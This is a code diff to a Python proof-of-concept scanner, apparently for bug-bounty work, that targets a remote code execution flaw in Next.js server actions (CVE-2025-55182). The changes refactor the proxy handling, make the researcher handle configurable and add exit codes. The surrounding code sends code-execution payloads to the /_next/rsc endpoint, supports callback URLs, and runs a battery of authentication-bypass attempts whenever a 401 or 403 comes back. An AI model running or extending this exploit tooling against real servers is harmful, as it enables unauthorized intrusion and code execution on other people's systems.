@@ -31,6 +31,8 @@ import time
 import random
 import secrets
 import re
+import os
+import sys
 from datetime import datetime
 import socket
 
@@ -109,6 +111,22 @@ def get_local_ip():
         return 'unknown'
 
 
+def setup_proxy(proxy_arg=None):
+    """
+    Setup proxy configuration from argument or environment variables.
+    Returns (proxies_dict, proxy_url, source) tuple.
+    """
+    if proxy_arg:
+        return {'http': proxy_arg, 'https': proxy_arg}, proxy_arg, "argument"
+    elif os.environ.get('PROXY'):
+        proxy = os.environ.get('PROXY')
+        return {'http': proxy, 'https': proxy}, proxy, "PROXY env"
+    elif os.environ.get('HTTP_PROXY'):
+        proxy = os.environ.get('HTTP_PROXY')
+        return {'http': proxy, 'https': os.environ.get('HTTPS_PROXY', proxy)}, proxy, "HTTP_PROXY env"
+    return None, None, None
+
+
 def handle_ssl_error(e, url):
     """Provide helpful guidance for SSL errors"""
     error_str = str(e).lower()
@@ -136,7 +154,7 @@ def generate_auth_bypass_attempts(base_url, endpoint):
     Generate various auth bypass attempts for testing.
     Returns list of (description, method, url, extra_headers) tuples.
     """
-    from urllib.parse import urlparse, urlunparse
+    from urllib.parse import urlparse
     parsed = urlparse(base_url)
     host = parsed.netloc
     scheme = parsed.scheme
@@ -235,19 +253,22 @@ def generate_auth_bypass_attempts(base_url, endpoint):
     return bypasses
 
 
-def test_single_bypass(bypass_info, payload, proxies, timeout, verify, callback_url=None):
+def test_single_bypass(bypass_info, payload, proxies, timeout, verify, callback_url=None, researcher='apskis'):
     """
     Test a single auth bypass attempt.
     Returns (success, status_code, response_preview) tuple.
     """
     desc, method, url, extra_headers = bypass_info
 
+    # Copy extra_headers to avoid mutating original
+    extra_headers = extra_headers.copy()
+
     headers = {
         'Content-Type': 'text/x-component',
         'Next-Action': 'test',
         'User-Agent': get_random_user_agent(),
         'X-Security-Test': 'true',
-        'X-Bug-Bounty-Handle': 'apskis',
+        'X-Bug-Bounty-Handle': researcher,
     }
 
     # Handle content-type override
@@ -281,7 +302,7 @@ def test_single_bypass(bypass_info, payload, proxies, timeout, verify, callback_
         return (False, "ERROR", str(e)[:100])
 
 
-def run_auth_bypass_tests(target_url, endpoint, payload, proxies, timeout, verify, callback_url=None):
+def run_auth_bypass_tests(target_url, endpoint, payload, proxies, timeout, verify, callback_url=None, researcher='apskis'):
     """
     Run all auth bypass tests and report results.
     """
@@ -302,7 +323,7 @@ def run_auth_bypass_tests(target_url, endpoint, payload, proxies, timeout, verif
         if i > 0 and i % 10 == 0:
             time.sleep(1)
 
-        success, status, preview = test_single_bypass(bypass_info, payload, proxies, timeout, verify, callback_url)
+        success, status, preview = test_single_bypass(bypass_info, payload, proxies, timeout, verify, callback_url, researcher)
 
         if success:
             if status == 200:
@@ -390,7 +411,7 @@ def create_math_payload():
     return payload, expected_result
 
 
-def send_math_poc(target_url, endpoint='/_next/rsc', proxy=None, callback_url=None, timeout=15, ca_cert=None):
+def send_math_poc(target_url, endpoint='/_next/rsc', proxy=None, callback_url=None, timeout=15, ca_cert=None, researcher='apskis'):
     """
     Send math-based PoC to demonstrate code execution
     """
@@ -400,19 +421,7 @@ def send_math_poc(target_url, endpoint='/_next/rsc', proxy=None, callback_url=No
     payload, expected_result = create_math_payload()
 
     # Setup proxy from argument or environment variable
-    proxies = None
-    proxy_source = None
-    if proxy:
-        proxies = {'http': proxy, 'https': proxy}
-        proxy_source = "argument"
-    elif os.environ.get('PROXY'):
-        proxy = os.environ.get('PROXY')
-        proxies = {'http': proxy, 'https': proxy}
-        proxy_source = "PROXY env"
-    elif os.environ.get('HTTP_PROXY'):
-        proxy = os.environ.get('HTTP_PROXY')
-        proxies = {'http': proxy, 'https': os.environ.get('HTTPS_PROXY', proxy)}
-        proxy_source = "HTTP_PROXY env"
+    proxies, proxy, proxy_source = setup_proxy(proxy)
 
     # Get IP addresses
     public_ip = get_public_ip(proxies, timeout)
@@ -432,7 +441,7 @@ def send_math_poc(target_url, endpoint='/_next/rsc', proxy=None, callback_url=No
         'Next-Action': 'test',
         'User-Agent': user_agent,
         'X-Security-Test': 'true',
-        'X-Bug-Bounty-Handle': 'apskis',
+        'X-Bug-Bounty-Handle': researcher,
         'X-Timestamp': timestamp,
         'X-Public-IP': public_ip
     }
@@ -444,7 +453,7 @@ def send_math_poc(target_url, endpoint='/_next/rsc', proxy=None, callback_url=No
     if proxies:
         print(f"[*] Proxy: {mask_credentials(proxy)} (from {proxy_source})")
     print(f"[*] User-Agent: {user_agent[:50]}...")
-    print(f"[*] Bug Bounty Handle: apskis")
+    print(f"[*] Bug Bounty Handle: {researcher}")
     print(f"[*] Math Test: {payload['expression']} = {expected_result}")
     print(f"[*] Marker: {payload['marker']}")
     print(f"[*] Timeout: {timeout}s")
@@ -550,7 +559,7 @@ def send_math_poc(target_url, endpoint='/_next/rsc', proxy=None, callback_url=No
             'timestamp': timestamp,
             'public_ip': public_ip,
             'local_ip': local_ip,
-            'researcher': 'apskis',
+            'researcher': researcher,
             'scanner_version': 'v2.18',
             'user_agent': user_agent,
             'proxy_used': mask_credentials(proxy) if proxy else None,
@@ -567,8 +576,8 @@ def send_math_poc(target_url, endpoint='/_next/rsc', proxy=None, callback_url=No
             'timestamp': timestamp,
             'public_ip': public_ip,
             'local_ip': local_ip,
-            'researcher': 'apskis',
-            'scanner_version': 'v2.17'
+            'researcher': researcher,
+            'scanner_version': 'v2.18'
         }
     except requests.exceptions.ConnectionError as e:
         print(f"[-] Connection Error: {str(e)[:100]}")
@@ -580,8 +589,8 @@ def send_math_poc(target_url, endpoint='/_next/rsc', proxy=None, callback_url=No
             'timestamp': timestamp,
             'public_ip': public_ip,
             'local_ip': local_ip,
-            'researcher': 'apskis',
-            'scanner_version': 'v2.17'
+            'researcher': researcher,
+            'scanner_version': 'v2.18'
         }
     except requests.exceptions.Timeout:
         print(f"[-] Timeout after {timeout}s - try increasing --timeout")
@@ -593,8 +602,8 @@ def send_math_poc(target_url, endpoint='/_next/rsc', proxy=None, callback_url=No
             'timestamp': timestamp,
             'public_ip': public_ip,
             'local_ip': local_ip,
-            'researcher': 'apskis',
-            'scanner_version': 'v2.17'
+            'researcher': researcher,
+            'scanner_version': 'v2.18'
         }
     except Exception as e:
         print(f"[-] Error: {str(e)}")
@@ -606,8 +615,8 @@ def send_math_poc(target_url, endpoint='/_next/rsc', proxy=None, callback_url=No
             'timestamp': timestamp,
             'public_ip': public_ip,
             'local_ip': local_ip,
-            'researcher': 'apskis',
-            'scanner_version': 'v2.17'
+            'researcher': researcher,
+            'scanner_version': 'v2.18'
         }
 
 
@@ -640,6 +649,8 @@ Disable with --no-auth-bypass if needed.
     parser.add_argument('--ca-cert', help='CA certificate bundle for internal sites')
     parser.add_argument('--no-auth-bypass', action='store_true',
                         help='Disable automatic auth bypass testing')
+    parser.add_argument('--researcher', default='apskis',
+                        help='Bug bounty handle for request headers (default: apskis)')
 
     args = parser.parse_args()
 
@@ -651,28 +662,19 @@ Disable with --no-auth-bypass if needed.
 ╚═══════════════════════════════════════════════════════════════╝
     """)
 
-    result = send_math_poc(args.url, args.endpoint, args.proxy, args.callback, args.timeout, args.ca_cert)
+    result = send_math_poc(args.url, args.endpoint, args.proxy, args.callback, args.timeout, args.ca_cert, args.researcher)
 
+    # Setup for bypass testing using helper function
     bypass_results = None
+    proxies, _, _ = setup_proxy(args.proxy)
+    verify = args.ca_cert if args.ca_cert else False
 
-    # Auto-run auth bypass tests on 401/403 if not disabled
+    # Run auth bypass tests only when 401/403 encountered (unless disabled)
     if result and result.get('status') in [401, 403] and not args.no_auth_bypass:
-        # Setup proxy for bypass tests
-        proxies = None
-        if args.proxy:
-            proxies = {'http': args.proxy, 'https': args.proxy}
-        elif os.environ.get('PROXY'):
-            proxy = os.environ.get('PROXY')
-            proxies = {'http': proxy, 'https': proxy}
-        elif os.environ.get('HTTP_PROXY'):
-            proxy = os.environ.get('HTTP_PROXY')
-            proxies = {'http': proxy, 'https': os.environ.get('HTTPS_PROXY', proxy)}
-
-        verify = args.ca_cert if args.ca_cert else False
         payload, _ = create_math_payload()
         
         bypass_results = run_auth_bypass_tests(
-            args.url, args.endpoint, payload, proxies, args.timeout, verify, args.callback
+            args.url, args.endpoint, payload, proxies, args.timeout, verify, args.callback, args.researcher
         )
 
     if result:
@@ -727,6 +729,14 @@ Disable with --no-auth-bypass if needed.
             print(f"    AUTH BYPASS → RCE (CVE-2025-55182)")
             print(f"\n[!] Re-run with successful bypass technique + callback")
             print(f"[!] to verify full exploitation chain")
+
+    # Exit codes: 0=vulnerable found, 1=not vulnerable/error, 2=bypass found
+    if result and result.get('vulnerable'):
+        sys.exit(0)
+    elif bypass_results and bypass_results.get('successful_bypasses'):
+        sys.exit(2)
+    else:
+        sys.exit(1)
 
 
 if __name__ == '__main__':
